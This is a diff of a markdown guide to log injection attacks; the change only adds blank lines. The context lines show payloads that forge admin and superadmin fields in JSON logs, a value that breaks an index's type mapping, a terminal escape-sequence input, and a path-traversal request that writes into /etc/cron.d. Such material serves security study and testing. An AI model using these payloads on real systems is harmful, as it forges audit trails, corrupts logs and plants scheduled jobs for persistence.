@@ -9,16 +9,19 @@ Modern apps use structured logging (JSON, XML) and centralized aggregation (Elas
 ### Field Injection
 
 App logs:
+
 ```json
 {"timestamp":"2026-03-15T10:30:00Z","level":"INFO","user":"INPUT","action":"login"}
 ```
 
 Inject:
+
 ```
 user1","admin":true,"role":"superadmin","action":"legit_action
 ```
 
 Result:
+
 ```json
 {"timestamp":"2026-03-15T10:30:00Z","level":"INFO","user":"user1","admin":true,"role":"superadmin","action":"legit_action","action":"login"}
 ```
@@ -46,6 +49,7 @@ Analysts searching for admin activity find forged entry.
 ### Index Mapping Conflict
 
 Inject value with different type — causes mapping conflict corrupting entire index:
+
 ```
 {"user_id": "not_a_number_anymore"}
 ```
@@ -110,6 +114,7 @@ INPUT = \x1b]1337;File=inline=1:BASE64_ENCODED_IMAGE\x07
 ## Log File Path Traversal
 
 If log filename includes user-controlled input:
+
 ```
 GET /api/action?client=../../../etc/cron.d/malicious_job
 # App writes to: /var/log/app/../../../etc/cron.d/malicious_job
